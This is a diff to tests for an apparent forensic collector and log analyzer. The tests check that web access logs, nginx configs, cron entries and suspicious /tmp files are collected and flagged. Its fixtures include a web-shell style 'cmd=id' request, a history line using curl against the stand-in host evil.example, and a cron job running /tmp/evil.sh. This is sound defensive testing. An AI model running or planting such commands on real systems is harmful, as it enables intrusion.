@@ -53,6 +53,10 @@ def test_analyzer():
             "2026-12-24T09:20:00+0800 srv sshd[1]: error: kex_exchange_identification: Connection closed by remote host evil.example",
             "2026-12-24T09:21:00+0800 srv cron[2]: info: normal message",
         ]) + "\n")
+        write_f(os.path.join(d, "logs", "www", "wwwlogs", "www.example.com.log"), "\n".join([
+            '203.0.113.9 - - [24/Dec/2026:09:30:00 +0800] "GET /uploads/x.php?cmd=id HTTP/1.1" 200 10 "-" "curl/7.68"',
+            '192.0.2.5 - - [24/Dec/2026:09:31:00 +0800] "GET / HTTP/1.1" 200 100 "-" "Mozilla/5.0"',
+        ]) + "\n")
         write_f(os.path.join(d, "config", "etc", "passwd"), "root:x:0:0:root:/root:/bin/bash\n")
         write_f(os.path.join(d, "meta", "ioc.txt"), "203.0.113.9\nevil.example\n")
 
@@ -76,6 +80,7 @@ def test_analyzer():
             assert needle in md, "missing in md: " + needle
         assert "203.0.113.9" in hits and "evil.example" in hits, "ioc hits missing"
         assert "auth_ok" in tl and "auth_fail" in tl and "web_suspicious" in tl and "web_error" in tl, "timeline kinds missing"
+        assert "wwwlogs" in tl and "cmd=id" in tl, "baota/wwwlogs access log not analyzed"
         assert "192.0.2.99" not in tl, "outside-window auth event leaked"
         assert "/old" not in tl, "outside-window web event leaked"
         assert "continuation line" not in tl
@@ -127,6 +132,11 @@ def test_collector_bash():
         write_f(os.path.join(d, "etc", "passwd"), "root:x:0:0:root:/root:/bin/bash\n")
         write_f(os.path.join(d, "etc", "crontab"), "*/5 * * * * root /tmp/evil.sh\n")
         write_f(os.path.join(d, "root", ".bash_history"), "whoami\ncurl http://evil.example/a\n")
+        write_f(os.path.join(d, "www", "wwwlogs", "site.log"), "\n".join([
+            '203.0.113.9 - - [24/Dec/2026:09:30:00 +0800] "GET /x HTTP/1.1" 200 10 "-" "curl/7.68"',
+        ]) + "\n")
+        write_f(os.path.join(d, "www", "server", "nginx", "conf", "nginx.conf"), "server { listen 80; }\n")
+        write_f(os.path.join(d, "tmp", "evil.sh"), "#!/bin/sh\nid\n")
 
         msys_root = to_msys_path(d)
         msys_out = to_msys_path(os.path.join(d, "out"))
@@ -156,6 +166,12 @@ bash "$3" -o "$4" -s "2026-12-24 00:00" -e "2026-12-24 23:59" -n
         assert os.path.exists(os.path.join(out_dir, "history", "root", ".bash_history")), "history not copied"
         cron_txt = open(os.path.join(out_dir, "persistence", "cron.txt"), encoding="utf-8", errors="replace").read()
         assert "evil.sh" in cron_txt, "cron not collected"
+        assert os.path.exists(os.path.join(out_dir, "logs", "www", "wwwlogs", "site.log")), "wwwlogs not collected"
+        assert os.path.exists(os.path.join(out_dir, "config", "www", "server", "nginx", "conf", "nginx.conf")), "baota nginx conf not copied"
+        tmp_txt = open(os.path.join(out_dir, "meta", "tmp_suspicious.txt"), encoding="utf-8", errors="replace").read()
+        assert "evil.sh" in tmp_txt, "tmp suspicious listing missing"
+        assert os.path.exists(os.path.join(out_dir, "meta", "packages.txt")), "packages list missing"
+        assert os.path.exists(os.path.join(out_dir, "meta", "web_recent.txt")), "web_recent missing"
         arch_path = os.path.join(d, "arch", "out.tar.gz")
         assert os.path.exists(arch_path), "collector archive missing"
         import tarfile
